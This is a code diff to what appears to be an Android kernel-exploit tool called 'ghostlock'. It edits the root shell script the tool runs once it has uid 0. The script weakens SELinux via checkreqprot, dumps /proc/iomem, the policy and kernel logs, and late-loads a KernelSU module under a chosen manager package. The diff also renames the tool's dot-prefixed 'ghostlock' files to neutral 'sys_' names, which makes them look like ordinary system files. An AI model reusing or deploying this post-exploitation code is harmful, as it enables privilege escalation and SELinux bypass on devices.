@@ -155,7 +155,7 @@ namespace ghostlock::attack {
                 session::g_exploit_session.profile.values();
         const char *release = values && values->uname_r ? values->uname_r : "";
 
-        snprintf(path.data(), path.size(), "%s/.ghostlock_iomem", (config::runtime_config_snapshot().home_dir.c_str()));
+        snprintf(path.data(), path.size(), "%s/sys_iomem", (config::runtime_config_snapshot().home_dir.c_str()));
         if (FILE *f = fopen(path.data(), "r")) {
             auto close_iomem = ghostlock::support::make_scope_exit(
                 [f]() noexcept { fclose(f); });
@@ -240,6 +240,7 @@ namespace ghostlock::attack {
             "LOG='%s'\n"
             "SAFE_MODE=%d\n"
             "KSUD='%s'\n"
+            "MANAGER='%s'\n"
             "echo \"[*] root script start uid=$(id -u) euid=$(id -u)\" >\"$LOG\"\n"
             "chmod 644 \"$LOG\" 2>/dev/null\n"
             "echo \"[*] seccomp=$(grep Seccomp /proc/self/status 2>/dev/null | tr '\\n' ' ')\" >>\"$LOG\"\n"
@@ -263,7 +264,7 @@ namespace ghostlock::attack {
             "fi\n"
             "if [ -z \"$KSUD\" ]; then KSUD=/data/local/tmp/ksud; fi\n"
             "if [ ! -x \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-            "echo \"[*] ksud=$KSUD\" >>\"$LOG\"\n"
+            "echo \"[*] ksud=$KSUD manager=$MANAGER\" >>\"$LOG\"\n"
             "echo \"[*] ksud_file=$(ls -l \"$KSUD\" 2>/dev/null)\" >>\"$LOG\"\n"
             "echo \"[*] uname=$(uname -r)\" >>\"$LOG\"\n"
             "if [ \"$(id -u)\" -ne 0 ]; then\n"
@@ -271,21 +272,40 @@ namespace ghostlock::attack {
             "  exit 1\n"
             "fi\n"
             /* the rename is atomic, so a failed read leaves the old dump in place */
-            "echo \"# $(uname -r)\" >\"$HOME_DIR/.ghostlock_iomem.new\"\n"
-            "if cat /proc/iomem >>\"$HOME_DIR/.ghostlock_iomem.new\" 2>/dev/null && grep -q 'System RAM' \"$HOME_DIR/.ghostlock_iomem.new\"; then\n"
-            "  mv \"$HOME_DIR/.ghostlock_iomem.new\" \"$HOME_DIR/.ghostlock_iomem\"\n"
-            "  chmod 644 \"$HOME_DIR/.ghostlock_iomem\" 2>/dev/null\n"
-            "  echo \"[*] iomem cache: cached $(wc -c <\"$HOME_DIR/.ghostlock_iomem\") bytes\" >>\"$LOG\"\n"
+            "echo \"# $(uname -r)\" >\"$HOME_DIR/sys_iomem.new\"\n"
+            "if cat /proc/iomem >>\"$HOME_DIR/sys_iomem.new\" 2>/dev/null && grep -q 'System RAM' \"$HOME_DIR/sys_iomem.new\"; then\n"
+            "  mv \"$HOME_DIR/sys_iomem.new\" \"$HOME_DIR/sys_iomem\"\n"
+            "  chmod 644 \"$HOME_DIR/sys_iomem\" 2>/dev/null\n"
+            "  echo \"[*] iomem cache: cached $(wc -c <\"$HOME_DIR/sys_iomem\") bytes\" >>\"$LOG\"\n"
             "else\n"
-            "  rm -f \"$HOME_DIR/.ghostlock_iomem.new\"\n"
+            "  rm -f \"$HOME_DIR/sys_iomem.new\"\n"
             "  echo '[!] iomem cache: /proc/iomem read failed' >>\"$LOG\"\n"
             "fi\n"
             /* debug archive: copy kernel/pstore/iomem evidence into the
              * --dump-kernel-log directory (empty disables the dump). */
             "DEBUG_DIR=\"%s\"\n"
+            "DUMP_DONE=0\n"
             "dump_debug() {\n"
             "  [ -n \"$DEBUG_DIR\" ] || return 0\n"
-            "  mkdir -p \"$DEBUG_DIR/pstore\" 2>/dev/null || { echo \"[!] debug dump: cannot write $DEBUG_DIR\" >>\"$LOG\"; return 0; }\n"
+            "  [ \"$DUMP_DONE\" = 1 ] && return 0\n"
+            "  DUMP_DONE=1\n"
+            /* The root child runs as uid 0 but keeps the app's SELinux label, so
+             * /storage/emulated/0 is only writable while permissive. Try the
+             * archive directory first, log why it failed, then fall back to the
+             * app-private home dir, which the app copies out on its next launch. */
+            "  OUT=\"$DEBUG_DIR\"\n"
+            "  if ! mkdir -p \"$OUT/pstore\" 2>\"$HOME_DIR/sys_dump.err\"; then\n"
+            "    echo \"[!] debug dump: cannot write $OUT: $(cat \"$HOME_DIR/sys_dump.err\" 2>/dev/null)\" >>\"$LOG\"\n"
+            "    echo \"[*] debug dump: uid=$(id -u) enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) dir=$(ls -ld \"$OUT\" 2>&1 | tr '\\n' ' ')\" >>\"$LOG\"\n"
+            "    OUT=\"$HOME_DIR/sys-dump\"\n"
+            "    if ! mkdir -p \"$OUT/pstore\" 2>/dev/null; then\n"
+            "      echo '[!] debug dump: no writable directory' >>\"$LOG\"\n"
+            "      rm -f \"$HOME_DIR/sys_dump.err\"\n"
+            "      return 0\n"
+            "    fi\n"
+            "    echo \"[*] debug dump: falling back to $OUT\" >>\"$LOG\"\n"
+            "  fi\n"
+            "  rm -f \"$HOME_DIR/sys_dump.err\"\n"
             "  {\n"
             "    echo '== uname -a =='\n"
             "    uname -a\n"
@@ -297,17 +317,17 @@ namespace ghostlock::attack {
             "    cat /proc/modules\n"
             "    echo '== selinux =='\n"
             "    getenforce 2>/dev/null\n"
-            "  } >\"$DEBUG_DIR/kernel-info.txt\" 2>&1\n"
-            "  if ! dmesg >\"$DEBUG_DIR/kernel-dmesg.log\" 2>&1; then\n"
-            "    echo '[!] dmesg unavailable' >>\"$DEBUG_DIR/kernel-dmesg.log\"\n"
+            "  } >\"$OUT/kernel-info.txt\" 2>&1\n"
+            "  if ! dmesg >\"$OUT/kernel-dmesg.log\" 2>&1; then\n"
+            "    echo '[!] dmesg unavailable' >>\"$OUT/kernel-dmesg.log\"\n"
             "  fi\n"
             "  for f in /sys/fs/pstore/*; do\n"
             "    [ -f \"$f\" ] || continue\n"
-            "    cp \"$f\" \"$DEBUG_DIR/pstore/\" 2>/dev/null\n"
+            "    cp \"$f\" \"$OUT/pstore/\" 2>/dev/null\n"
             "  done\n"
-            "  cp /proc/iomem \"$DEBUG_DIR/iomem.txt\" 2>/dev/null\n"
-            "  cp \"$LOG\" \"$DEBUG_DIR/ksu.log\" 2>/dev/null\n"
-            "  echo \"[*] debug dump written to $DEBUG_DIR\" >>\"$LOG\"\n"
+            "  cp /proc/iomem \"$OUT/iomem.txt\" 2>/dev/null\n"
+            "  cp \"$LOG\" \"$OUT/ksu.log\" 2>/dev/null\n"
+            "  echo \"[*] debug dump written to $OUT\" >>\"$LOG\"\n"
             "}\n"
             "# W1's 64-bit child pointer makes adjacent booleans non-zero.\n"
             "echo 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
@@ -335,7 +355,7 @@ namespace ghostlock::attack {
             "  echo \"[*] safe mode: $n module(s) disabled\" >>\"$LOG\"\n"
             "fi\n"
             "# step 1: restore policy\n"
-            "POLICY=$(mktemp \"$HOME_DIR/.ghostlock_policy.XXXXXX\") || {\n"
+            "POLICY=$(mktemp \"$HOME_DIR/sys_policy.XXXXXX\") || {\n"
             "  echo '[!] cannot create policy dump' >>\"$LOG\"\n"
             "  exit 1\n"
             "}\n"
@@ -392,9 +412,16 @@ namespace ghostlock::attack {
             "    echo '[!] ksud missing; cannot late-load' >>\"$LOG\"\n"
             "    exit 1\n"
             "  fi\n"
-            "  echo \"[*] late-load kmi=$KMI\" >>\"$LOG\"\n"
+            "  echo \"[*] late-load kmi=$KMI manager=$MANAGER\" >>\"$LOG\"\n"
             "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-            "  \"$KSUD\" late-load --kmi \"$KMI\" >>\"$LOG\" 2>&1\n"
+            /* --package-name is the manager identity the module keeps; without it
+             * ksud falls back to its build-time default and the pre-installed
+             * KernelSU app becomes the manager instead of this one. */
+            "  if [ -n \"$MANAGER\" ]; then\n"
+            "    \"$KSUD\" late-load --kmi \"$KMI\" --package-name \"$MANAGER\" >>\"$LOG\" 2>&1\n"
+            "  else\n"
+            "    \"$KSUD\" late-load --kmi \"$KMI\" >>\"$LOG\" 2>&1\n"
+            "  fi\n"
             "  echo \"[*] late-load exit=$?\" >>\"$LOG\"\n"
             "fi\n"
             "echo \"[*] temp su uid=$(id -u); watching kernelsu.ko\" >>\"$LOG\"\n"
@@ -403,6 +430,8 @@ namespace ghostlock::attack {
             "  if grep -q kernelsu /proc/modules 2>/dev/null; then KSU_READY=1; break; fi\n"
             "  sleep 0.1\n"
             "done\n"
+            "echo \"[*] selinux tail: enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) label=$(cat /proc/self/attr/current 2>/dev/null)\" >>\"$LOG\"\n"
+            "dump_debug\n"
             "if [ \"$KSU_READY\" -ne 1 ]; then\n"
             "  echo '[!] KernelSU module not loaded' >>\"$LOG\"\n"
             "  exit 1\n"
@@ -411,14 +440,20 @@ namespace ghostlock::attack {
             "if [ \"$KSU_ALREADY\" -eq 1 ]; then\n"
             "  echo \"[*] kernelsu already loaded; restoring enforcing\" >>\"$LOG\"\n"
             "  echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
+            "  echo \"[*] enforce restore: now=$(cat /sys/fs/selinux/enforce 2>/dev/null) label=$(cat /proc/self/attr/current 2>/dev/null)\" >>\"$LOG\"\n"
             "fi\n"
             "else\n"
             "  echo '[!] fixup failed; SELinux left permissive' >>\"$LOG\"\n"
-            "fi\n",
+            "fi\n"
+            /* Last line of the script: its presence proves the tail ran to the
+             * end, its absence after a verdict line means the shell was killed
+             * or frozen before finishing (the log is the only witness left). */
+            "echo \"[*] script tail done\" >>\"$LOG\"\n",
             (config::runtime_config_snapshot().home_dir.c_str()),
             (config::runtime_config_snapshot().ksu_log_path.c_str()),
             session::g_exploit_session.profile.safe_mode() ? 1 : 0,
             (config::runtime_config_snapshot().ksud_path.c_str()),
+            (config::runtime_config_snapshot().ksu_manager_package.c_str()),
             (config::runtime_config_snapshot().debug_dir.c_str()));
         if (n < 0 || n >= static_cast<int32_t>(script.size())) {
             pr_warning("root script too long\n");
